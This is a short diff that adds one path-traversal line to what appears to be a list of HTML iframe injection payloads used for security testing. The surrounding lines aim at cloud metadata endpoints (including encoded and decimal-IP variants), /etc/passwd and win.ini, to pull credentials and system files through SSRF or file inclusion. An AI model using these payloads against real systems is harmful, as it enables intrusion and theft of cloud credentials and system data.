@@ -26,6 +26,7 @@
 <iframe src="http://metadata.google.internal/computeMetadata/v1/"></iframe>
 <iframe src="http://169.254.169.254/computeMetadata/v1/"></iframe>
 <iframe src="file:///etc/passwd"></iframe>
+<iframe src="/../../../../../../../../../../etc/passwd"></iframe>
 <iframe src="file:///c:/windows/win.ini"></iframe>
 <iframe src="http:%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F"></iframe>
 <iframe src="http://2852039166/latest/meta-data/"></iframe>
